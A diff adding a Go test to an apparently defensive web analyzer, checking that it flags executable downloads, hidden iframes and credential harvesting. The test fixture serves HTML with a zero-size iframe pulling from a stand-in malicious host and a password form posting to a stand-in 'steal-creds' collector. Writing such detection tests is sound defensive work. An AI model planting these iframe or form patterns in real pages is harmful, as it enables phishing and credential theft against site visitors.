@@ -65,4 +65,35 @@ func TestAnalyzeHTTPAndTech(t *testing.T) {
 			t.Fatalf("expected DOM-HTTP-SSRF-BLOCKED FAIL, got status=%s findings=%+v", out.HTTPResult.Status, out.Findings)
 		}
 	})
+
+	t.Run("detects executable payloads, hidden external iframes, and credential harvesting", func(t *testing.T) {
+		srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+			w.Header().Set("Content-Type", "application/x-msdownload")
+			w.Header().Set("Content-Security-Policy", "default-src 'self'")
+			w.Header().Set("X-Frame-Options", "DENY")
+			w.Header().Set("X-Content-Type-Options", "nosniff")
+			_, _ = w.Write([]byte(`<html><body>
+				<iframe width="0" height="0" src="https://evil-loader.example/drop.html"></iframe>
+				<form action="https://steal-creds.example/collect"><input type="password" name="pw"></form>
+			</body></html>`))
+		}))
+		defer srv.Close()
+
+		target, _ := NormalizeTarget(srv.URL, KindURL)
+		out := AnalyzeHTTPAndTech(context.Background(), target, HTTPConfig{
+			AllowLoopbackForTest: true,
+		})
+		if out.HTTPResult.Status != EngineFail {
+			t.Fatalf("expected EngineFail on executable+phishing+iframe payload, got %s", out.HTTPResult.Status)
+		}
+		found := map[string]bool{}
+		for _, f := range out.Findings {
+			found[f.RuleID] = true
+		}
+		for _, want := range []string{"DOM-HTTP-EXECUTABLE-PAYLOAD", "DOM-HTTP-HIDDEN-IFRAME", "DOM-HTTP-CREDENTIAL-EXFIL"} {
+			if !found[want] {
+				t.Fatalf("expected %s in HTTP findings, got %+v", want, out.Findings)
+			}
+		}
+	})
 }
